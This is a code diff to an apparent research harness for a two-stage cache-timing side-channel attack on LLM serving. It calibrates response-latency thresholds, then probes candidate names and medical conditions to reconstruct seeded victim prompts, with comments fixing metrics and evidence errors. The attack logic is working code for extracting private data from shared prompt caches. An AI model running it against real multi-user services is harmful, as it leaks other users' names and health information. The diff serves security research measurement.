@@ -82,18 +82,30 @@ from kv_attack.two_stage_victim_seeder import (
 from kv_attack.victim_seeder import build_aligned_system_prompt
 
 
+# ── Information-theoretic constants ───────────────────────────────────────────
 
-N_NAMES       = len(FIRST_NAMES) * len(LAST_NAMES)
-N_CONDITIONS  = len(MEDICAL_CONDITIONS)
-VOCAB_SIZE    = N_NAMES * N_CONDITIONS
-H0_BITS       = math.log2(VOCAB_SIZE)
+N_NAMES       = len(FIRST_NAMES) * len(LAST_NAMES)   # 100
+N_CONDITIONS  = len(MEDICAL_CONDITIONS)               # 20
+VOCAB_SIZE    = N_NAMES * N_CONDITIONS                # 2000
+H0_BITS       = math.log2(VOCAB_SIZE)                # ≈ 10.97
 
-BLQ_ADAPTIVE_EXPECTED      = H0_BITS / 79.2
-BLQ_LINEAR_WEEK12_EXPECTED = H0_BITS / 1302.5
+# Analytical BLQ for the adaptive two-stage algorithm
+BLQ_ADAPTIVE_EXPECTED      = H0_BITS / 79.2          # 0.13837
+# NOTE (fixed 2026-10-11): this was H0_BITS / 762.4 ("Week 12 baseline"), i.e.
+# the mean query count from the 5-victim baseline run (kv_attack_results.json).
+# That was correct when written (Week 12, only 5 victims existed yet), but
+# Issue #2 later established the n=50 baseline (kv_attack_results_50.json,
+# mean_total_api_calls=1302.5) as the canonical comparison point, and this
+# constant was never updated to match — so every "improvement factor" computed
+# against it was comparing the two-stage n=50 result to a stale, smaller-n,
+# apples-to-oranges baseline. Updated to use the n=50 baseline mean.
+BLQ_LINEAR_WEEK12_EXPECTED = H0_BITS / 1302.5        # 0.00842 (n=50 baseline, kv_attack_results_50.json)
 
+# Eviction parameters — same victim-structured approach as Week 12
 EVICT_N_REQUESTS = 500
 
 
+# ── Result dataclass ──────────────────────────────────────────────────────────
 
 @dataclass
 class TwoStageResult:
@@ -118,6 +130,7 @@ class TwoStageResult:
     t2_threshold_ms       : float = T2_THRESHOLD_MS
 
 
+# ── Cache eviction (victim-structured, same as Week 12) ───────────────────────
 
 def evict_cache_two_stage(
     backend       : BackendClient,
@@ -148,6 +161,7 @@ def evict_cache_two_stage(
     return calls
 
 
+# ── Name list & condition list builders ───────────────────────────────────────
 
 def _shuffled_names(seed: int) -> list[str]:
     names = [f"{f} {l}" for f in FIRST_NAMES for l in LAST_NAMES]
@@ -163,17 +177,20 @@ def _shuffled_conditions(seed: int) -> list[str]:
     return conds
 
 
+# ── Information-theoretic metrics ─────────────────────────────────────────────
 
 def _compute_it_metrics(
     total_calls  : int,
     s1_calls     : int,
     s2_calls     : int,
+    t1_ms_used   : float | None = None,
+    t2_ms_used   : float | None = None,
 ) -> dict:
     blq_empirical = H0_BITS / max(total_calls, 1)
     return {
         "vocab_size"               : VOCAB_SIZE,
         "prior_entropy_bits"       : round(H0_BITS, 4),
-        "h_after_stage1_bits"      : round(math.log2(N_CONDITIONS), 4),
+        "h_after_stage1_bits"      : round(math.log2(N_CONDITIONS), 4),  # 4.32 bits
         "h_after_stage2_bits"      : 0.0,
         "total_api_calls"          : total_calls,
         "stage1_api_calls"         : s1_calls,
@@ -182,18 +199,36 @@ def _compute_it_metrics(
         "blq_adaptive_theoretical" : round(BLQ_ADAPTIVE_EXPECTED, 6),
         "blq_linear_week12"        : round(BLQ_LINEAR_WEEK12_EXPECTED, 6),
         "improvement_vs_linear"    : round(blq_empirical / BLQ_LINEAR_WEEK12_EXPECTED, 4),
-        "t1_threshold_ms"          : T1_THRESHOLD_MS,
-        "t2_threshold_ms"          : T2_THRESHOLD_MS,
+        # Fixed 2026-10-15: these used to be the hardcoded module-level
+        # T1_THRESHOLD_MS/T2_THRESHOLD_MS constants from
+        # two_stage_victim_seeder.py (438.8/177.1 — stale analytical
+        # estimates from before calibration existed), regardless of what
+        # threshold the calibration step actually computed and passed into
+        # this specific run. That made every per-victim record's nested
+        # information_theory block silently wrong whenever the real
+        # calibrated threshold differed from the old analytical guess (it
+        # always does, by 100s of ms, since the calibrated value is
+        # empirical and varies run to run — e.g. the 2026-10-15 50-victim
+        # rerun actually used 492.5/162.8 ms, not 438.8/177.1). Now threaded
+        # through from the real t1_ms/t2_ms the attack was actually run with.
+        "t1_threshold_ms"          : t1_ms_used if t1_ms_used is not None else T1_THRESHOLD_MS,
+        "t2_threshold_ms"          : t2_ms_used if t2_ms_used is not None else T2_THRESHOLD_MS,
+        "t1_threshold_analytical_ms": T1_THRESHOLD_MS,
+        "t2_threshold_analytical_ms": T2_THRESHOLD_MS,
         "note": (
             "True two-stage adaptive (Week 13). Stage 1 probes 100 names "
             "(expected ~50 queries) using the name-only block region. "
             "Stage 2 probes 20 conditions (expected ~10 queries). "
             "BLQ theoretical = 10.97 / 79.2 = 0.1384. "
-            "Improvement vs linear Week 12 = BLQ_empirical / BLQ_linear_week12."
+            "Improvement vs linear Week 12 = BLQ_empirical / BLQ_linear_week12. "
+            "t1_threshold_ms/t2_threshold_ms are the REAL calibrated "
+            "thresholds this run actually used; the _analytical_ms fields "
+            "are the fixed theoretical estimates for reference only."
         ),
     }
 
 
+# ── Calibration (two thresholds) ──────────────────────────────────────────────
 
 def calibrate_two_stage(
     backend            : BackendClient,
@@ -251,6 +286,7 @@ def calibrate_two_stage(
     true_cond = gt["condition"]
     true_dob  = gt["dob"]
 
+    # ── HIT samples: same prompt repeated N times — all N are cache hits ──────
     hit_prompt = build_two_stage_prompt(
         system_prefix, true_name, true_dob, true_cond, tokenizer
     )
@@ -258,32 +294,40 @@ def calibrate_two_stage(
           f"(192 blocks, same prompt repeated) ...")
     hit_ttfts = backend.measure_ttft_repeated(hit_prompt, n=n_samples)
 
+    # ── S1_HIT samples: right name + UNIQUE wrong condition each call ─────────
+    # Appending a unique hex suffix keeps the name block hash identical
+    # (same true_name) while making the condition block hash unique on every
+    # call, so the condition blocks never accumulate in cache.
     print(f"[calibrate_v2] Measuring {n_samples} S1_HIT samples "
           f"(128 name blocks hit, 64 cond blocks miss — unique dummy cond each call) ...")
     s1_hit_ttfts = np.array([
         backend.measure_ttft(
             build_two_stage_prompt(
                 system_prefix, true_name, true_dob,
-                f"{_DUMMY_CONDITION}_{_uuid.uuid4().hex[:8]}",
-                tokenizer, use_dummy_cond=False,
+                f"{_DUMMY_CONDITION}_{_uuid.uuid4().hex[:8]}",  # unique each call
+                tokenizer, use_dummy_cond=False,  # use the passed condition, not hardcoded
             )
         )
         for _ in range(n_samples)
     ])
 
+    # ── MISS samples: unique wrong name each call ──────────────────────────────
+    # Same pattern as miss_prompt_factory() in attacker.py. The UUID prefix
+    # guarantees block N is unique per call → never cached → always a cold miss.
     print(f"[calibrate_v2] Measuring {n_samples} MISS samples "
           f"(0 blocks hit — unique UUID name each call) ...")
     miss_ttfts = np.array([
         backend.measure_ttft(
             build_two_stage_prompt(
                 system_prefix,
-                f"MISS{_uuid.uuid4().hex[:12]}",
+                f"MISS{_uuid.uuid4().hex[:12]}",  # unique name per call
                 true_dob, _DUMMY_CONDITION, tokenizer,
             )
         )
         for _ in range(n_samples)
     ])
 
+    # ── Separability checks ───────────────────────────────────────────────────
     KS_ALPHA = 1e-8
     ks_hit_miss,  p_hit_miss  = scipy.stats.ks_2samp(hit_ttfts, miss_ttfts)
     ks_s1_miss,   p_s1_miss   = scipy.stats.ks_2samp(s1_hit_ttfts, miss_ttfts)
@@ -301,14 +345,28 @@ def calibrate_two_stage(
     print(f"[calibrate_v2] KS s1/miss:    stat={ks_s1_miss:.4f}  p={p_s1_miss:.2e}")
     print(f"[calibrate_v2] KS hit/s1_hit: stat={ks_hit_s1:.4f}  p={p_hit_s1:.2e}")
 
+    # Guard: the base hit-vs-miss channel must exist
     if p_hit_miss >= KS_ALPHA:
         raise RuntimeError(
             f"[calibrate_v2] FATAL: HIT vs MISS not separable "
             f"(p={p_hit_miss:.2e}). APC may be disabled or victims not seeded."
         )
 
-    intermediate_feasible = (p_s1_miss < KS_ALPHA) and (p_hit_s1 < KS_ALPHA)
+    # Guard: the intermediate S1_HIT level must exist for the two-stage attack
+    # Fixed 2026-10-20: p_s1_miss/p_hit_s1 are numpy float64 (from
+    # scipy.stats.ks_2samp), so `<` produces a numpy boolean, not a native
+    # Python bool. In recent numpy versions that type's class name is
+    # literally "bool" (not the older "bool_"), which made
+    # `json.dump(..., default=str)`-style fixes misleading and, worse, broke
+    # plain `json.dump()` calls with no default handler at all (e.g.
+    # run_load_test_v2.py's checkpoint saves) with "Object of type bool is
+    # not JSON serializable" — despite this looking like a native bool
+    # everywhere in the code. Cast explicitly so every caller downstream
+    # gets a real Python bool, not just the ones with a custom JSON encoder.
+    intermediate_feasible = bool((p_s1_miss < KS_ALPHA) and (p_hit_s1 < KS_ALPHA))
     if not intermediate_feasible:
+        # Don't raise — let the harness decide whether to fall back.
+        # The 'feasible' flag in the return dict signals the harness.
         print(
             f"[calibrate_v2] WARNING: Intermediate S1_HIT level NOT separable. "
             f"p_s1_miss={p_s1_miss:.2e}, p_hit_s1={p_hit_s1:.2e}. "
@@ -316,6 +374,7 @@ def calibrate_two_stage(
             f"Fall back to linear_early_exit (adaptive_reconstructor)."
         )
 
+    # ── Youden-J thresholds ───────────────────────────────────────────────────
     def youden_threshold(pos: np.ndarray, neg: np.ndarray) -> float:
         """Youden-J optimal threshold separating pos (hits) from neg (misses)."""
         all_v  = np.concatenate([pos, neg])
@@ -332,8 +391,8 @@ def calibrate_two_stage(
         idx    = int(np.argmax(j))
         return float((sv[idx] + sv[idx + 1]) / 2.0)
 
-    t1 = youden_threshold(s1_hit_ttfts, miss_ttfts)
-    t2 = youden_threshold(hit_ttfts,    s1_hit_ttfts)
+    t1 = youden_threshold(s1_hit_ttfts, miss_ttfts)    # S1_HIT is positive; MISS is negative
+    t2 = youden_threshold(hit_ttfts,    s1_hit_ttfts)  # HIT is positive; S1_HIT is negative
 
     print(f"[calibrate_v2] T1 (name gate)      = {t1:.1f} ms  "
           f"(analytical: {T1_THRESHOLD_MS:.1f} ms)")
@@ -361,9 +420,21 @@ def calibrate_two_stage(
         "t1_analytical_ms"       : T1_THRESHOLD_MS,
         "t2_analytical_ms"       : T2_THRESHOLD_MS,
         "s1_hit_analytical_ms"   : T_S1_HIT_MS,
+        # Added 2026-10-18 (Issue #5 fix): the raw per-sample TTFT arrays were
+        # always computed above (hit_ttfts/s1_hit_ttfts/miss_ttfts) but never
+        # returned — only their means/stds were. That meant no caller could
+        # compute ROC-AUC/TPR@FPR from real data; run_load_test_v2.py's real
+        # backend path (_run_real_load_level) never computed these metrics at
+        # all, while the files cited as "real" ROC-AUC evidence for L1/L4
+        # (load-test-2026-09-15-963f972a.json, load-test-2026-09-14-8b003a55.json)
+        # turned out to be backend="mock" (simulated), not real measurements.
+        "hit_ttfts_ms"           : [round(float(x), 4) for x in hit_ttfts],
+        "s1_hit_ttfts_ms"        : [round(float(x), 4) for x in s1_hit_ttfts],
+        "miss_ttfts_ms"          : [round(float(x), 4) for x in miss_ttfts],
     }
 
 
+# ── Main reconstruction ───────────────────────────────────────────────────────
 
 def reconstruct_victim_two_stage(
     backend        : BackendClient,
@@ -407,6 +478,10 @@ def reconstruct_victim_two_stage(
                     ttft_ms: float, is_hit: bool) -> None:
         if _raw_fh is None:
             return
+        # predicted_cache_state: this project's cache has 3 levels (full hit,
+        # S1-hit/partial, full miss), but a single stage's gate only tells us
+        # "below this stage's threshold or not" — label accordingly rather
+        # than overclaiming a 3-way classification from a 2-way gate.
         state = "below_threshold (candidate accepted)" if is_hit else "above_threshold (candidate rejected)"
         _raw_fh.write(json.dumps({
             "run_id": run_id,
@@ -420,6 +495,7 @@ def reconstruct_victim_two_stage(
         }) + "\n")
         _raw_fh.flush()
 
+    # ── Stage 1: Name elimination ─────────────────────────────────────────────
     names      = _shuffled_names(seed=candidate_seed)
     s1_calls   = 0
     s1_log     : list[dict] = []
@@ -430,6 +506,13 @@ def reconstruct_victim_two_stage(
 
     for probe_idx, cand_name in enumerate(names):
 
+        # Reseed victim's full prompt to keep blocks fresh in LRU
+        # Stage 1 reseed: send the FULL victim prompt (correct name + correct condition).
+        # Do NOT use victim_record["stage1_probe"] — that uses use_dummy_cond=True which
+        # hardcodes "diabetes" as the condition. Reseeding with "diabetes" accumulates
+        # diabetes condition blocks in the cache, causing Stage 2 to find "diabetes" as
+        # a spurious full HIT before the victim's real condition is ever encountered.
+        # Using the full prompt keeps the CORRECT condition in cache for Stage 2.
         if probe_idx > 0 and probe_idx % RESEED_EVERY == 0:
             try:
                 backend.measure_ttft(victim_record["prompt"])
@@ -437,11 +520,28 @@ def reconstruct_victim_two_stage(
             except Exception as exc:
                 print(f"[reconstructor_v2] WARNING: Stage 1 reseed failed: {exc}")
 
+        # Stage 1 probe: name block + UNIQUE dummy condition block.
+        # CRITICAL: must use a unique dummy condition per probe, not the
+        # fixed _DUMMY_CONDITION. If the same dummy condition is reused,
+        # its filler blocks (blocks N+129..N+191) get cached after the
+        # first probe — subsequent probes then HIT those cached condition
+        # blocks regardless of the candidate name, making Stage 1 useless.
+        # Fix: append a unique hex suffix so each probe's condition block
+        # has a unique hash, guaranteeing a cold miss every time.
         unique_dummy = f"{_DUMMY_CONDITION}_{uuid.uuid4().hex[:8]}"
         probe = build_two_stage_prompt(
             system_prefix, cand_name, dob, unique_dummy, tokenizer,
-            use_dummy_cond=False,
+            use_dummy_cond=False,   # use the passed unique condition, not the hardcoded one
         )
+        # Stage 1 probe: ALWAYS measure with N=1 (single call).
+        # Cache timing oracles require the FIRST TTFT — that is the cold-miss
+        # measurement. If N>1, call 1 caches the probe, and calls 2..N are
+        # always cache hits (~182 ms). The mean then collapses to
+        # (MISS + HIT + HIT...) / N ≈ 635 ms for ALL candidates — both
+        # correct and wrong names return the same averaged value, making
+        # Stage 1 unable to distinguish anything.
+        # N_REPEATS_CONFIRM (=3) is correct for confirming a known HIT
+        # (same prompt, expect consistent fast TTFT). N=1 is correct here.
         mean_ttft  = backend.measure_ttft(probe)
         s1_calls  += 1
 
@@ -461,6 +561,7 @@ def reconstruct_victim_two_stage(
             confirmed_name = cand_name
             break
 
+    # Stage 1 fallback: pick lowest TTFT name if no hit
     if confirmed_name is None:
         best = min(s1_log, key=lambda x: x["mean_ttft"])
         confirmed_name = best["name"]
@@ -468,6 +569,7 @@ def reconstruct_victim_two_stage(
               f"Stage 1 NO HIT — fallback to best guess '{confirmed_name}' "
               f"(TTFT={best['mean_ttft']:.1f} ms)")
 
+    # ── Stage 2: Condition scan ───────────────────────────────────────────────
     conditions         = _shuffled_conditions(seed=candidate_seed)
     s2_calls           = 0
     s2_log             : list[dict] = []
@@ -479,6 +581,7 @@ def reconstruct_victim_two_stage(
 
     for probe_idx, cand_cond in enumerate(conditions):
 
+        # Reseed victim's full prompt periodically
         if probe_idx > 0 and probe_idx % RESEED_EVERY == 0:
             try:
                 backend.measure_ttft(victim_record["prompt"])
@@ -508,6 +611,11 @@ def reconstruct_victim_two_stage(
             confirmed_condition = cand_cond
             break
 
+    # Stage 2 fallback: no probe crossed t2_ms → take the condition with the
+    # lowest observed TTFT as the best guess. This is statistically correct if
+    # the TTFT distributions are separable (condition gate works); if they are
+    # not separable, the fallback is a random guess and success_rate will be low.
+    # The feasibility guard in week13_harness should have caught this case first.
     if confirmed_condition is None:
         best = min(s2_log, key=lambda x: x["mean_ttft"])
         confirmed_condition = best["condition"]
@@ -517,6 +625,7 @@ def reconstruct_victim_two_stage(
               f"If this is wrong, T2={t2_ms:.1f} ms may be miscalibrated — "
               f"re-run calibrate_two_stage() with more samples.")
 
+    # ── Confirmation ──────────────────────────────────────────────────────────
     confirm_probe = build_two_stage_prompt(
         system_prefix, confirmed_name, dob, confirmed_condition, tokenizer
     )
@@ -532,6 +641,7 @@ def reconstruct_victim_two_stage(
           f"ttft={conf_ttft:.1f} ms  "
           f"total_calls={total_calls} (s1={s1_calls}, s2={s2_calls}, confirm={confirm_calls})")
 
+    # ── Metrics ───────────────────────────────────────────────────────────────
     recovered   = {"name": confirmed_name, "condition": confirmed_condition, "dob": dob}
     evaluated   = ["name", "condition"]
     correct     = sum(1 for k in evaluated if gt.get(k) == recovered.get(k))
@@ -550,7 +660,8 @@ def reconstruct_victim_two_stage(
     if _raw_fh is not None:
         _raw_fh.close()
 
-    it_metrics = _compute_it_metrics(total_calls, s1_calls, s2_calls)
+    it_metrics = _compute_it_metrics(total_calls, s1_calls, s2_calls,
+                                      t1_ms_used=t1_ms, t2_ms_used=t2_ms)
 
     return TwoStageResult(
         victim_id           = victim_id,
@@ -575,6 +686,7 @@ def reconstruct_victim_two_stage(
     )
 
 
+# ── Aggregate metrics ─────────────────────────────────────────────────────────
 
 def aggregate_two_stage(results: list[TwoStageResult]) -> dict:
     total_calls = [r.total_api_calls for r in results]
@@ -584,9 +696,18 @@ def aggregate_two_stage(results: list[TwoStageResult]) -> dict:
                    for r in results]
 
     mean_calls     = float(np.mean(total_calls))
-    mean_blq       = float(np.mean(blq_list))
+    mean_blq       = float(np.mean(blq_list))                 # mean of per-victim (H0/calls_i)
     improvement    = mean_blq / BLQ_LINEAR_WEEK12_EXPECTED
 
+    # Added 2026-10-11 (claim_evidence_matrix.md correction pass): `mean_blq`
+    # above is the mean of each victim's OWN bits-per-query ratio, which is
+    # always >= H0/mean(calls) by Jensen's inequality and gets pulled up by any
+    # victim that happens to finish in very few queries. H0/mean(calls) is the
+    # more standard, less inflatable definition and is kept alongside rather
+    # than replacing `mean_blq`, so existing consumers of this field are
+    # unaffected. Use blq_ratio_of_means / blq_improvement_factor_ratio_of_means
+    # as the headline number in the paper; report mean_blq only if the
+    # definition is stated explicitly.
     blq_ratio_of_means            = H0_BITS / mean_calls
     improvement_ratio_of_means    = blq_ratio_of_means / BLQ_LINEAR_WEEK12_EXPECTED
 
